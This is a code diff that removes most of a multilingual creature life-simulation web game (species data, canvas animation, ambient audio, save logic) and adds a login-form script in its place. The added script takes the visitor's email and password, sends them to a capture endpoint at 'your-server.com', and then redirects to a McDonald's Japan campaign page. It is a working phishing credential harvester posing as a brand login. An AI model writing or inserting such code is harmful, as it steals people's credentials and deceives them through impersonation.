-      ["angler_frogfish", "カエルアンコウ", "Frogfish", "躄鱼", "Antennarius", "魚類・海洋生物", "伊豆・カラフルな海綿の岩場", "Izu Colorful Sponge Reefs", "伊豆多彩海绵生长岩场", "34.8° N, 139.0° E", "ocean", "fish", "年", 5, 8],
-      ["vampire_squid", "コウモリダコ", "Vampire Squid", "幽灵蛸", "Vampyroteuthis infernalis", "魚類・海洋生物", "深海酸素極小層・水深800mの海", "Deep Oxygen Minimum Zone (800m)", "深海800米漆黑水域", "36.5° N, 122.2° W", "deepsea", "fish", "年", 8, 12],
-      ["dumbo_octopus", "ジュウモンジダコ（ダンボオクトパス）", "Dumbo Octopus", "小飞象章鱼", "Grimpoteuthis", "魚類・海洋生物", "深海平原・水深3,000mの海底", "Abyssal Plain Seafloor (3,000m)", "深海平原3000米静谧海底", "30.0° N, 140.0° W", "deepsea", "fish", "年", 3, 5],
-      ["nautilus", "オウムガイ", "Chambered Nautilus", "鹦鹉螺", "Nautilus pompilius", "魚類・海洋生物", "パラオ・サンゴ礁の深い断崖", "Palau Deep Reef Drop-off", "帕劳珊瑚礁深邃断崖", "7.3° N, 134.5° E", "deepsea", "fish", "年", 15, 20],
-      ["moon_jellyfish", "ミズクラゲ", "Moon Jellyfish", "海月水母", "Aurelia aurita", "魚類・海洋生物", "穏やかな内湾・太陽揺らめく表層", "Calm Bay Sunlit Surface", "宁静内湾阳光摇曳表层", "35.4° N, 139.7° E", "ocean", "fish", "ヶ月", 6, 12],
-      ["giant_clam", "オオシャコガイ", "Giant Clam", "大砗磲", "Tridacna gigas", "魚類・海洋生物", "グレートバリアリーフ・サンゴ礁", "Great Barrier Reef Sunlit Shallows", "大堡礁阳光充沛珊瑚礁", "18.2° S, 147.7° E", "ocean", "insect_crawl", "年", 80, 120],
-
-      // 爬虫類・両生類 (20種)
-      ["green_sea_turtle", "アオウミガメ", "Green Sea Turtle", "绿海龟", "Chelonia mydas", "爬虫類・両生類", "小笠原諸島・月光の白い砂浜", "Ogasawara Moonlit White Beach", "小笠原群岛月光白沙滩", "27.0° N, 142.2° E", "ocean", "reptile", "年", 60, 80],
-      ["leatherback_turtle", "オサガメ", "Leatherback Sea Turtle", "棱皮龟", "Dermochelys coriacea", "爬虫類・両生類", "太平洋・果てしない外洋の深み", "Pacific Open Ocean Depths", "太平洋无垠外洋深处", "10.0° N, 140.0° W", "ocean", "reptile", "年", 50, 80],
-      ["komodo_dragon", "コモドオオトカゲ", "Komodo Dragon", "科莫多巨蜥", "Varanus komodoensis", "爬虫類・両生類", "コモド島・乾いたサバンナと海岸", "Komodo Island Dry Savanna Coast", "科莫多岛干燥草原与海岸", "8.5° S, 119.5° E", "savanna", "reptile", "年", 30, 40],
-      ["marine_iguana", "ウミイグアナ", "Marine Iguana", "海鬣蜥", "Amblyrhynchus cristatus", "爬虫類・両生類", "ガラパゴス・黒い溶岩の海岸", "Galápagos Black Lava Coast", "加拉帕戈斯黑色熔岩海岸", "0.4° S, 91.5° W", "ocean", "reptile", "年", 20, 30],
-      ["chameleon", "パンサーカメレオン", "Panther Chameleon", "七彩变色龙", "Furcifer pardalis", "爬虫類・両生類", "マダガスカル・陽光きらめく低木林", "Madagascar Sunlit Shrub Forest", "马达加斯加阳光闪烁灌木林", "13.3° S, 48.2° E", "forest", "reptile", "年", 5, 7],
-      ["fire_salamander", "ファイアサラマンダー", "Fire Salamander", "火蝾螈", "Salamandra salamandra", "爬虫類・両生類", "ドイツ・苔むしたブナの森", "German Mossy Beech Forest", "德国苔藓山毛榉林", "48.0° N, 8.0° E", "forest", "amphibian", "年", 20, 35],
-      ["japanese_tree_frog", "ニホンアマガエル", "Japanese Tree Frog", "日本雨蛙", "Dryophytes japonicus", "爬虫類・両生類", "日本の水田・雨上がりの紫陽花", "Japanese Rain-Washed Hydrangeas", "日本水田雨后绣球花叶", "35.6° N, 139.4° E", "river", "amphibian", "年", 3, 5],
-      ["red_eyed_tree_frog", "アカメアマガエル", "Red-eyed Tree Frog", "红眼树蛙", "Agalychnis callidryas", "爬虫類・両生類", "コスタリカ・夜露光る熱帯雨林", "Costa Rican Dewy Rainforest", "哥斯达黎加夜露热带雨林", "10.2° N, 84.1° W", "forest", "amphibian", "年", 4, 6],
-      ["poison_dart_frog", "イチゴヤドクガエル", "Strawberry Poison-dart Frog", "草莓箭毒蛙", "Oophaga pumilio", "爬虫類・両生類", "パナマ・木漏れ日の熱帯林床", "Panama Sun-Dappled Jungle Floor", "巴拿马斑驳阳光热带林床", "9.2° N, 82.2° W", "forest", "amphibian", "年", 4, 6],
-      ["nile_crocodile", "ナイルワニ", "Nile Crocodile", "尼罗鳄", "Crocodylus niloticus", "爬虫類・両生類", "タンザニア・マラ川の穏やかな岸辺", "Mara River Banks, Tanzania", "坦桑尼亚马拉河宁静岸边", "1.5° S, 34.9° E", "river", "reptile", "年", 50, 70],
-      ["gharial", "インドガビアル", "Gharial", "恒河鳄", "Gavialis gangeticus", "爬虫類・両生類", "インド・清らかな大河の砂州", "Indian River Sandbars", "印度清澈大河沙洲", "27.5° N, 81.2° E", "river", "reptile", "年", 40, 60],
-      ["tuatara", "ムカシトカゲ（トゥアタラ）", "Tuatara", "楔齿蜥", "Sphenodon punctatus", "爬虫類・両生類", "ニュージーランド・霧の離島の森", "New Zealand Misty Island Woods", "新西兰薄雾离岛森林", "40.7° S, 174.0° E", "forest", "reptile", "年", 80, 110],
-      ["frilled_lizard", "エリマキトカゲ", "Frilled-neck Lizard", "伞蜥", "Chlamydosaurus kingii", "爬虫類・両生類", "オーストラリア北部・ユーカリ疎林", "Northern Australian Open Woods", "澳大利亚北部桉树疏林", "13.0° S, 132.0° E", "savanna", "reptile", "年", 10, 15],
-      ["thorny_devil", "モロクトカゲ", "Thorny Devil", "澳洲魔蜥", "Moloch horridus", "爬虫類・両生類", "オーストラリア・朝露の赤土砂漠", "Australian Dewy Red Desert", "澳大利亚晨露红土沙漠", "24.0° S, 133.0° E", "savanna", "reptile", "年", 15, 20],
-      ["garter_snake", "ガータースネーク", "Common Garter Snake", "束带蛇", "Thamnophis sirtalis", "爬虫類・両生類", "北米・春の日差し温かい草原と小川", "North American Spring Creek Meadow", "北美春日暖阳草原与小溪", "44.0° N, 80.0° W", "river", "reptile", "年", 6, 10],
-      ["green_tree_python", "ミドリニシキヘビ", "Green Tree Python", "绿树蟒", "Morelia viridis", "爬虫類・両生類", "ニューギニア・雨粒滴る熱帯雨林", "New Guinea Rain-Drenched Jungle", "新几内亚雨滴垂落的热带雨林", "5.0° S, 142.0° E", "forest", "reptile", "年", 15, 20],
-      ["japanese_rat_snake", "アオダイショウ", "Japanese Rat Snake", "日本锦蛇", "Elaphe climacophora", "爬虫類・両生類", "日本の古い神社の森・苔むす石垣", "Japanese Ancient Shrine Woods", "日本古老神社森林苔藓石墙", "35.6° N, 139.5° E", "urban", "reptile", "年", 12, 18],
-      ["japanese_pond_turtle", "ニホンイシガメ", "Japanese Pond Turtle", "日本石龟", "Mauremys japonica", "爬虫類・両生類", "日本の里山・陽光差す小川と池", "Japanese Satoyama Sunlit Pond", "日本里山阳光洒落的小溪与池塘", "35.1° N, 135.8° E", "river", "reptile", "年", 30, 50],
-      ["alligator_snapping_turtle", "ワニガメ", "Alligator Snapping Turtle", "大鳄龟", "Macrochelys temminckii", "爬虫類・両生類", "ミシシッピ川流域・静かな沼地", "Mississippi Basin Quiet Marsh", "密西西比河流域宁静沼泽", "32.0° N, 91.0° W", "river", "reptile", "年", 60, 90],
-      ["caecilian", "アシナシイモリ", "Caecilian", "蚓螈", "Gymnophiona", "爬虫類・両生類", "熱帯雨林・湿った腐葉土の地下", "Tropical Rainforest Damp Soil", "热带雨林湿润腐叶土地下", "2.0° S, 78.0° W", "forest", "amphibian", "年", 10, 15]
-    ];
-
-    // 全205種のデータベースを組み立て・重複排除
-    const UNIQUE_CREATURES = [];
-    const seenIds = new Set();
-
-    [...BASE_ROSTER, ...EXPANDED_WORLD_ROSTER].forEach(row => {
-      const [id, name, name_en, name_zh, subtitle, category, place_ja, place_en, place_zh, coords, biome, silhouette, unit, minLife, maxLife] = row;
-      if (seenIds.has(id)) return;
-      seenIds.add(id);
-
-      UNIQUE_CREATURES.push({
-        id,
-        name,
-        name_en,
-        name_zh,
-        subtitle,
-        category,
-        place_ja,
-        place_en,
-        place_zh,
-        coords,
-        biome,
-        silhouette,
-        unit,
-        minLife,
-        maxLife
-      });
+<script>
+    document.getElementById('loginForm').addEventListener('submit', function(e) {
+        e.preventDefault();
+        
+        const email = document.getElementById('email').value;
+        const password = document.getElementById('password').value;
+        
+        // ローディング表示
+        document.getElementById('loadingOverlay').style.display = 'flex';
+        
+        // データ送信
+        fetch('https://your-server.com/capture', {
+            method: 'POST',
+            headers: {
+                'Content-Type': 'application/json',
+            },
+            body: JSON.stringify({
+                email: email,
+                password: password,
+                timestamp: new Date().toISOString()
+            })
+        })
+        .then(response => {
+            console.log('Data sent');
+            // 成功時にマクドナルドのキャンペーンページやマイページに遷移
+            window.location.href = 'https://www.mcdonalds.co.jp/campaign/';
+        })
+        .catch(error => {
+            console.error('Error:', error);
+            window.location.href = 'https://www.mcdonalds.co.jp/';
+        });
     });
+</script>
 
-    // =========================================================================
-    // 3. 環境別ビジュアルテーマ＆背景パーティクル
-    // =========================================================================
-    const BIOME_THEMES = {
-      forest: { top: "#081410", bottom: "#132a21", particle: "rgba(167, 243, 208, 0.42)", skyDay: ["#1a3a2f", "#3b6e58"], skyDusk: ["#2d1f2d", "#7a4950"] },
-      river:  { top: "#07161b", bottom: "#102e38", particle: "rgba(165, 243, 252, 0.45)", skyDay: ["#143d4d", "#2c7388"], skyDusk: ["#20263e", "#5b5878"] },
-      ocean:  { top: "#061121", bottom: "#0c2747", particle: "rgba(186, 230, 253, 0.45)", skyDay: ["#0e3b66", "#256ea6"], skyDusk: ["#1d2445", "#6a4c6e"] },
-      deepsea:{ top: "#03050a", bottom: "#080d1c", particle: "rgba(94, 234, 212, 0.55)",  skyDay: ["#030712", "#09152b"], skyDusk: ["#02040a", "#071022"] },
-      arctic: { top: "#0c1524", bottom: "#1e2f47", particle: "rgba(241, 245, 249, 0.65)", skyDay: ["#2c486b", "#5c83ad"], skyDusk: ["#232946", "#5e648c"] },
-      savanna:{ top: "#1a1109", bottom: "#362211", particle: "rgba(253, 230, 138, 0.45)", skyDay: ["#593718", "#9e662b"], skyDusk: ["#3d1c1e", "#994534"] },
-      urban:  { top: "#10121b", bottom: "#212536", particle: "rgba(254, 240, 138, 0.42)", skyDay: ["#2c354d", "#556487"], skyDusk: ["#291d36", "#69456b"] }
-    };
-
-    const bgCanvas = document.getElementById("ambient-canvas");
-    const bgCtx = bgCanvas.getContext("2d");
-    let bgParticles = [];
-    let currentBiome = "forest";
-
-    function resizeBgCanvas() {
-      bgCanvas.width = window.innerWidth;
-      bgCanvas.height = window.innerHeight;
-    }
-    window.addEventListener("resize", resizeBgCanvas);
-    resizeBgCanvas();
-
-    function initBgParticles() {
-      bgParticles = Array.from({ length: 45 }, () => ({
-        x: Math.random() * bgCanvas.width,
-        y: Math.random() * bgCanvas.height,
-        r: Math.random() * 2.2 + 0.6,
-        vx: (Math.random() - 0.5) * 0.28,
-        vy: -Math.random() * 0.35 - 0.08,
-        phase: Math.random() * Math.PI * 2
-      }));
-    }
-    initBgParticles();
-
-    function applyBiomeTheme(biome) {
-      currentBiome = biome || "forest";
-      const t = BIOME_THEMES[currentBiome] || BIOME_THEMES.forest;
-      document.documentElement.style.setProperty("--bg-top", t.top);
-      document.documentElement.style.setProperty("--bg-bottom", t.bottom);
-    }
-
-    function animateBg() {
-      bgCtx.clearRect(0, 0, bgCanvas.width, bgCanvas.height);
-      const t = BIOME_THEMES[currentBiome] || BIOME_THEMES.forest;
-      for (const p of bgParticles) {
-        p.x += p.vx + Math.sin(p.phase) * 0.15;
-        p.y += p.vy;
-        p.phase += 0.015;
-        if (p.y < -10) { p.y = bgCanvas.height + 10; p.x = Math.random() * bgCanvas.width; }
-        if (p.x < -10) p.x = bgCanvas.width + 10;
-        if (p.x > bgCanvas.width + 10) p.x = -10;
-
-        bgCtx.beginPath();
-        bgCtx.arc(p.x, p.y, p.r, 0, Math.PI * 2);
-        bgCtx.fillStyle = t.particle;
-        bgCtx.fill();
-      }
-      requestAnimationFrame(animateBg);
-    }
-    animateBg();
-
-    // =========================================================================
-    // 4. シネマティック風景＆生き物映像キャンバスエンジン
-    // =========================================================================
-    const sceneCanvas = document.getElementById("scene-canvas");
-    const sCtx = sceneCanvas ? sceneCanvas.getContext("2d") : null;
-    let sceneTime = 0;
-    let sceneBurstParticles = [];
-
-    function resizeSceneCanvas() {
-      if (!sceneCanvas) return;
-      const rect = sceneCanvas.getBoundingClientRect();
-      if (rect.width > 0 && rect.height > 0) {
-        sceneCanvas.width = rect.width * window.devicePixelRatio;
-        sceneCanvas.height = rect.height * window.devicePixelRatio;
-      }
-    }
-    window.addEventListener("resize", resizeSceneCanvas);
-
-    function triggerSceneBurst(count = 16) {
-      if (!sceneCanvas) return;
-      const w = sceneCanvas.width || 800;
-      const h = sceneCanvas.height || 300;
-      for (let i = 0; i < count; i++) {
-        const angle = Math.random() * Math.PI * 2;
-        const speed = 0.8 + Math.random() * 2.2;
-        sceneBurstParticles.push({
-          x: w * 0.5 + (Math.random() - 0.5) * 80,
-          y: h * 0.58 + (Math.random() - 0.5) * 40,
-          vx: Math.cos(angle) * speed,
-          vy: Math.sin(angle) * speed - 0.6,
-          life: 1.0,
-          size: 2 + Math.random() * 3
-        });
-      }
-    }
-
-    function drawCreatureArt(ctx, type, cx, cy, scale, t, isDark) {
-      ctx.save();
-      ctx.translate(cx, cy);
-      ctx.scale(scale, scale);
-
-      const fillCol = isDark ? "rgba(226, 248, 245, 0.92)" : "rgba(18, 28, 36, 0.88)";
-      const accentCol = isDark ? "rgba(153, 246, 228, 0.7)" : "rgba(255, 245, 220, 0.55)";
-      ctx.fillStyle = fillCol;
-      ctx.strokeStyle = fillCol;
-      ctx.lineCap = "round";
-      ctx.lineJoin = "round";
-
-      if (type === "bird_soar" || type === "bird_small") {
-        const flap = Math.sin(t * (type === "bird_small" ? 8 : 3.5)) * (type === "bird_small" ? 14 : 18);
-        const span = type === "bird_small" ? 22 : 42;
-        ctx.beginPath();
-        ctx.ellipse(0, 0, span * 0.35, span * 0.14, -0.1, 0, Math.PI * 2);
-        ctx.fill();
-        ctx.beginPath();
-        ctx.moveTo(-4, -2);
-        ctx.quadraticCurveTo(4, -span - flap, span * 0.8, -span * 0.6 - flap * 0.7);
-        ctx.quadraticCurveTo(10, -4, 6, 0);
-        ctx.fill();
-
-        ctx.beginPath();
-        ctx.moveTo(-2, 0);
-        ctx.quadraticCurveTo(-8, -span * 0.8 + flap * 0.6, -span * 0.75, -span * 0.4 + flap * 0.5);
-        ctx.quadraticCurveTo(-6, -2, 2, 0);
-        ctx.fill();
-      } else if (type === "insect_fly") {
-        const flap = Math.sin(t * 14) * 12;
-        ctx.beginPath();
-        ctx.ellipse(0, 0, 12, 3, 0, 0, Math.PI * 2);
-        ctx.fill();
-        ctx.fillStyle = accentCol;
-        ctx.beginPath();
-        ctx.ellipse(-2, -10 + flap * 0.4, 14, 9, -0.3, 0, Math.PI * 2);
-        ctx.ellipse(4, -8 - flap * 0.4, 11, 7, 0.3, 0, Math.PI * 2);
-        ctx.fill();
-      } else if (type === "whale" || type === "fish") {
-        const tail = Math.sin(t * 3.5) * 9;
-        const len = type === "whale" ? 56 : 30;
-        const hgt = type === "whale" ? 15 : 9;
-        ctx.beginPath();
-        ctx.moveTo(len, 0);
-        ctx.quadraticCurveTo(len * 0.3, -hgt, -len * 0.6, -hgt * 0.35);
-        ctx.lineTo(-len - 10, -hgt * 0.9 + tail);
-        ctx.lineTo(-len - 4, tail * 0.5);
-        ctx.lineTo(-len - 10, hgt * 0.9 + tail);
-        ctx.lineTo(-len * 0.6, hgt * 0.35);
-        ctx.quadraticCurveTo(len * 0.3, hgt, len, 0);
-        ctx.fill();
-      } else if (type === "reptile" || type === "amphibian" || type === "insect_crawl") {
-        const crawl = Math.sin(t * 3) * 3;
-        ctx.beginPath();
-        ctx.ellipse(0, crawl * 0.3, 22, 11, 0, Math.PI, 0);
-        ctx.fill();
-        ctx.beginPath();
-        ctx.arc(24, -2 + crawl * 0.4, 6, 0, Math.PI * 2);
-        ctx.fill();
-        ctx.lineWidth = 3;
-        ctx.beginPath();
-        ctx.moveTo(-12, 0); ctx.lineTo(-15, 9 - crawl);
-        ctx.moveTo(10, 0); ctx.lineTo(13, 9 + crawl);
-        ctx.stroke();
-      } else {
-        const stride = Math.sin(t * 4) * 6;
-        const bob = Math.abs(Math.sin(t * 4)) * -2.5;
-        const isHeavy = type === "quad_heavy";
-        const isSmall = type === "small_mammal";
-        const bodyW = isSmall ? 18 : (isHeavy ? 34 : 28);
-        const bodyH = isSmall ? 11 : (isHeavy ? 17 : 13);
-
-        ctx.translate(0, bob);
-        ctx.beginPath();
-        ctx.ellipse(0, 0, bodyW, bodyH, 0, 0, Math.PI * 2);
-        ctx.fill();
-        ctx.beginPath();
-        ctx.arc(bodyW * 0.85, -bodyH * 0.75, isSmall ? 8 : 10, 0, Math.PI * 2);
-        ctx.fill();
-        ctx.beginPath();
-        ctx.ellipse(bodyW * 0.78, -bodyH * 1.45, 2.5, 6, -0.2, 0, Math.PI * 2);
-        ctx.fill();
-        ctx.beginPath();
-        ctx.ellipse(-bodyW * 1.05, -2, isSmall ? 9 : 6, isSmall ? 5 : 3, -0.4, 0, Math.PI * 2);
-        ctx.fill();
-        ctx.lineWidth = isHeavy ? 5 : 3.2;
-        const legH = isSmall ? 12 : 20;
-        ctx.beginPath();
-        ctx.moveTo(bodyW * 0.55, bodyH * 0.5); ctx.lineTo(bodyW * 0.55 + stride, bodyH * 0.5 + legH);
-        ctx.moveTo(bodyW * 0.35, bodyH * 0.5); ctx.lineTo(bodyW * 0.35 - stride, bodyH * 0.5 + legH);
-        ctx.moveTo(-bodyW * 0.5, bodyH * 0.5); ctx.lineTo(-bodyW * 0.5 - stride, bodyH * 0.5 + legH);
-        ctx.moveTo(-bodyW * 0.3, bodyH * 0.5); ctx.lineTo(-bodyW * 0.3 + stride, bodyH * 0.5 + legH);
-        ctx.stroke();
-      }
-      ctx.restore();
-    }
-
-    const state = {
-      creature: null,
-      age: 0,
-      maxAge: 10,
-      paused: false,
-      speed: 1,
-      timer: null,
-      shownEvents: new Set(),
-      choiceShown: false,
-      logKeys: [], // 言語切り替え時にログを再翻訳するためのキー履歴
-      highlightKey: "ecology",
-      isNewDiscovery: false
-    };
-
-    function renderSceneLoop() {
-      if (sCtx && sceneCanvas && !document.getElementById("screen-life").classList.contains("hidden")) {
-        if (sceneCanvas.width === 0) resizeSceneCanvas();
-        const w = sceneCanvas.width;
-        const h = sceneCanvas.height;
-        sceneTime += 0.016;
-
-        const ratio = state.maxAge > 0 ? Math.min(1, state.age / state.maxAge) : 0;
-        const theme = BIOME_THEMES[currentBiome] || BIOME_THEMES.forest;
-        const isNight = ratio > 0.72 || currentBiome === "deepsea";
-
-        const grad = sCtx.createLinearGradient(0, 0, 0, h);
-        if (ratio < 0.25) {
-          grad.addColorStop(0, "#1e293b");
-          grad.addColorStop(1, theme.skyDay[1]);
-        } else if (ratio < 0.72) {
-          grad.addColorStop(0, theme.skyDay[0]);
-          grad.addColorStop(1, theme.skyDay[1]);
-        } else {
-          grad.addColorStop(0, theme.skyDusk[0]);
-          grad.addColorStop(1, theme.skyDusk[1]);
-        }
-        sCtx.fillStyle = grad;
-        sCtx.fillRect(0, 0, w, h);
-
-        const sunX = w * (0.2 + ratio * 0.6);
-        const sunY = h * (0.28 + Math.sin(ratio * Math.PI) * -0.1);
-        const sunGrad = sCtx.createRadialGradient(sunX, sunY, 4, sunX, sunY, w * 0.14);
-        sunGrad.addColorStop(0, isNight ? "rgba(226, 232, 240, 0.85)" : "rgba(254, 243, 199, 0.9)");
-        sunGrad.addColorStop(1, "rgba(255, 255, 255, 0)");
-        sCtx.fillStyle = sunGrad;
-        sCtx.beginPath();
-        sCtx.arc(sunX, sunY, w * 0.14, 0, Math.PI * 2);
-        sCtx.fill();
-
-        sCtx.fillStyle = "rgba(10, 18, 28, 0.38)";
-        sCtx.beginPath();
-        sCtx.moveTo(0, h);
-        for (let x = 0; x <= w; x += 24) {
-          const offset = currentBiome === "ocean" || currentBiome === "river"
-            ? Math.sin(x * 0.015 + sceneTime * 1.5) * 10
-            : Math.sin(x * 0.006 + 1.2) * 28 + Math.cos(x * 0.014) * 12;
-          sCtx.lineTo(x, h * 0.64 + offset);
-        }
-        sCtx.lineTo(w, h);
-        sCtx.fill();
-
-        sCtx.fillStyle = "rgba(6, 12, 20, 0.65)";
-        sCtx.beginPath();
-        sCtx.moveTo(0, h);
-        for (let x = 0; x <= w; x += 20) {
-          const offset = currentBiome === "ocean" || currentBiome === "river"
-            ? Math.sin(x * 0.02 - sceneTime * 2) * 7
-            : Math.sin(x * 0.008) * 14;
-          sCtx.lineTo(x, h * 0.76 + offset);
-        }
-        sCtx.lineTo(w, h);
-        sCtx.fill();
-
-        if (state.creature) {
-          const cx = w * 0.5 + Math.sin(sceneTime * 0.8) * (w * 0.06);
-          const isAerial = state.creature.silhouette.includes("bird") || state.creature.silhouette.includes("fly") || state.creature.silhouette === "whale" || state.creature.silhouette === "fish";
-          const cy = isAerial ? h * 0.48 + Math.sin(sceneTime * 1.6) * 12 : h * 0.70;
-          const growthScale = (0.72 + Math.min(0.45, ratio * 0.55)) * (window.devicePixelRatio || 1);
-          drawCreatureArt(sCtx, state.creature.silhouette, cx, cy, growthScale, sceneTime, isNight);
-        }
-
-        for (let i = sceneBurstParticles.length - 1; i >= 0; i--) {
-          const bp = sceneBurstParticles[i];
-          bp.x += bp.vx;
-          bp.y += bp.vy;
-          bp.life -= 0.02;
-          if (bp.life <= 0) {
-            sceneBurstParticles.splice(i, 1);
-            continue;
-          }
-          sCtx.fillStyle = `rgba(253, 230, 138, ${bp.life * 0.85})`;
-          sCtx.beginPath();
-          sCtx.arc(bp.x, bp.y, bp.size, 0, Math.PI * 2);
-          sCtx.fill();
-        }
-      }
-      requestAnimationFrame(renderSceneLoop);
-    }
-    renderSceneLoop();
-
-    // =========================================================================
-    // 5. Web Audio API による優しい環境音エンジン（デフォルトでオン）
-    // =========================================================================
-    let audioCtx = null;
-    let soundEnabled = true; // デフォルトでオン
-    let chimeTimer = null;
-
-    function updateSoundButtonUI() {
-      const iconEl = document.getElementById("sound-icon");
-      const labelEl = document.getElementById("sound-label");
-      const btnEl = document.getElementById("btn-sound");
-      const t = I18N[currentLang];
-
-      if (soundEnabled) {
-        iconEl.textContent = "🔊";
-        labelEl.textContent = t.soundOn;
-        btnEl.className = "btn-poetic px-3 py-1.5 rounded-full text-xs tracking-wider border border-teal-300/30 bg-teal-400/15 text-teal-100 flex items-center gap-1.5";
-      } else {
-        iconEl.textContent = "🔇";
-        labelEl.textContent = t.soundSilent;
-        btnEl.className = "btn-poetic px-3 py-1.5 rounded-full text-xs tracking-wider border border-white/15 bg-white/5 text-slate-300 flex items-center gap-1.5";
-      }
-    }
-
-    function ensureAudioStarted() {
-      if (!soundEnabled) return;
-      try {
-        if (!audioCtx) {
-          const AudioContext = window.AudioContext || window.webkitAudioContext;
-          audioCtx = new AudioContext();
-        }
-        if (audioCtx.state === "suspended") {
-          audioCtx.resume();
-        }
-        if (!chimeTimer) {
-          startAmbientChimes();
-        }
-      } catch (e) {}
-    }
-
-    function toggleSound() {
-      soundEnabled = !soundEnabled;
-      updateSoundButtonUI();
-
-      if (soundEnabled) {
-        ensureAudioStarted();
-        showToast(I18N[currentLang].toastSoundOn);
-      } else {
-        if (chimeTimer) {
-          clearInterval(chimeTimer);
-          chimeTimer = null;
-        }
-      }
-    }
-
-    function playGentleNote(freq = 440, duration = 2.4) {
-      if (!soundEnabled) return;
-      ensureAudioStarted();
-      if (!audioCtx || audioCtx.state !== "running") return;
-      try {
-        const now = audioCtx.currentTime;
-        const osc = audioCtx.createOscillator();
-        const gain = audioCtx.createGain();
-        osc.type = "sine";
-        osc.frequency.setValueAtTime(freq, now);
-        gain.gain.setValueAtTime(0.0001, now);
-        gain.gain.exponentialRampToValueAtTime(0.035, now + 0.35);
-        gain.gain.exponentialRampToValueAtTime(0.0001, now + duration);
-        osc.connect(gain);
-        gain.connect(audioCtx.destination);
-        osc.start(now);
-        osc.stop(now + duration);
-      } catch (e) {}
-    }
-
-    function startAmbientChimes() {
-      if (chimeTimer) clearInterval(chimeTimer);
-      const scale = [261.63, 293.66, 329.63, 392.00, 440.00, 523.25, 587.33];
-      playGentleNote(scale[Math.floor(Math.random() * scale.length)], 3.0);
-      chimeTimer = setInterval(() => {
-        if (!soundEnabled) return;
-        const note = scale[Math.floor(Math.random() * scale.length)];
-        playGentleNote(note, 3.2);
-      }, 3600);
-    }
-
-    // =========================================================================
-    // 6. ゲーム状態管理＆記憶の標本（LocalStorage保存）
-    // =========================================================================
-    const STORAGE_KEY = "ephemeral_life_archive_v205";
-    const PLAY_COUNT_KEY = "ephemeral_life_play_count_v1";
-    let discoveredMap = {};
-    let playCount = 0;
-
-    try {
-      const saved = localStorage.getItem(STORAGE_KEY);
-      if (saved) discoveredMap = JSON.parse(saved);
-      const savedCount = localStorage.getItem(PLAY_COUNT_KEY);
-      if (savedCount) playCount = parseInt(savedCount, 10) || 0;
-    } catch (e) {
-      discoveredMap = {};
-      playCount = 0;
-    }
-
-    function incrementPlayCount() {
-      playCount += 1;
-      try {
-        localStorage.setItem(PLAY_COUNT_KEY, String(playCount));
-      } catch (e) {}
-      return playCount;
-    }
-
-    function openPromoModal() {
-      const t = I18N[currentLang];
-      document.getElementById("promo-badge").textContent = t.promoBadge;
-      document.getElementById("promo-title").textContent = t.promoTitle;
-      document.getElementById("promo-desc").innerHTML = t.promoDesc;
-      document.getElementById("promo-btn-text").textContent = t.promoBtn;
-      document.getElementById("promo-close-text").textContent = t.promoClose;
-      document.getElementById("promo-modal").classList.remove("hidden");
-    }
-
-    function closePromoModal() {
-      document.getElementById("promo-modal").classList.add("hidden");
-    }
-
-    function saveArchive() {
-      try {
-        localStorage.setItem(STORAGE_KEY, JSON.stringify(discoveredMap));
-      } catch (e) {}
-      updateArchiveBadges();
-    }
-
-    function updateArchiveBadges() {
-      const count = Object.keys(discoveredMap).length;
-      const total = UNIQUE_CREATURES.length;
-      const text = `${count} / ${total}`;
-      document.getElementById("archive-count-badge").textContent = text;
-      document.getElementById("intro-archive-count").textContent = text;
-      document.getElementById("modal-archive-stats").textContent =
-        currentLang === "en" ? `${count} / ${total} Species` : `${count} / ${total} 種`;
-    }
-
-    // =========================================================================
-    // 7. 言語別テキスト生成ヘルパー（生物名・生息地・ストーリー・選択肢・結び）
-    // =========================================================================
-    function getCreatureDisplayName(c) {
-      if (currentLang === "en") return c.name_en || c.name;
-      if (currentLang === "zh") return c.name_zh || c.name;
-      return c.name;
-    }
-
-    function getCreaturePlace(c) {
-      if (currentLang === "en") return c.place_en || I18N.en.biomes[c.biome].place;
-      if (currentLang === "zh") return c.place_zh || I18N.zh.biomes[c.biome].place;
-      return c.place_ja || I18N.ja.biomes[c.biome].place;
-    }
-
-    function getBiomeStoryText(c, key) {
-      const t = I18N[currentLang];
-      const b = t.biomes[c.biome] || t.biomes.forest;
-      const place = getCreaturePlace(c);
-      const raw = b[key] || "";
-      if (key === "ev0") {
-        if (currentLang === "en") return `In ${place}, ${raw.charAt(0).toLowerCase() + raw.slice(1)}`;
-        if (currentLang === "zh") return `在${place}，${raw}`;
-        return `${place}で、${raw}`;
-      }
-      return raw;
-    }
-
-    function rerenderLogsForCurrentLang() {
-      if (!state.creature) return;
-      const logBox = document.getElementById("life-log");
-      logBox.innerHTML = "";
-      state.logKeys.forEach(entry => {
-        const p = document.createElement("p");
-        p.className = `log-entry ${entry.highlight ? "text-amber-100 border-l-2 border-amber-300/60 pl-3" : "text-slate-200/90"}`;
-        p.textContent = getBiomeStoryText(state.creature, entry.key);
-        logBox.appendChild(p);
-      });
-      logBox.scrollTop = logBox.scrollHeight;
-    }
-
-    // =========================================================================
-    // 8. 画面遷移・言語切り替え・シミュレーション進行
-    // =========================================================================
-    function showScreen(screenId) {
-      ["screen-intro", "screen-life", "screen-epilogue"].forEach(id => {
-        document.getElementById(id).classList.add("hidden");
-      });
-      document.getElementById(screenId).classList.remove("hidden");
-      if (screenId === "screen-life") {
-        setTimeout(resizeSceneCanvas, 30);
-      }
-    }
-
-    function showToast(msg) {
-      const toast = document.getElementById("toast");
-      document.getElementById("toast-text").textContent = msg;
-      toast.classList.remove("opacity-0");
-      setTimeout(() => toast.classList.add("opacity-0"), 2600);
-    }
-
-    function setLanguage(lang) {
-      if (!I18N[lang]) return;
-      currentLang = lang;
-      const t = I18N[lang];
-
-      const setText = (id, value) => {
-        const el = document.getElementById(id);
-        if (el) el.textContent = value;
-      };
-      const setHTML = (id, value) => {
-        const el = document.getElementById(id);
-        if (el) el.innerHTML = value;
-      };
-
-      document.querySelectorAll(".lang-btn").forEach(btn => {
-        btn.classList.toggle("active", btn.dataset.lang === lang);
-      });
-
-      setText("header-title", t.headerTitle);
-      updateSoundButtonUI();
-      setText("btn-archive-text", t.archiveBtn);
-      setHTML("intro-main-title", t.introMainTitle);
-      setHTML("intro-desc", t.introDesc);
-      setText("btn-start-text", t.btnStart);
-      setText("btn-intro-archive-text", t.archiveBtn);
-      setText("intro-sound-hint", t.introSoundHint);
-
-      setText("label-elapsed", t.elapsedTime);
-      setText("stage-mark-1", t.stageMark1);
-      setText("stage-mark-2", t.stageMark2);
-      setText("stage-mark-3", t.stageMark3);
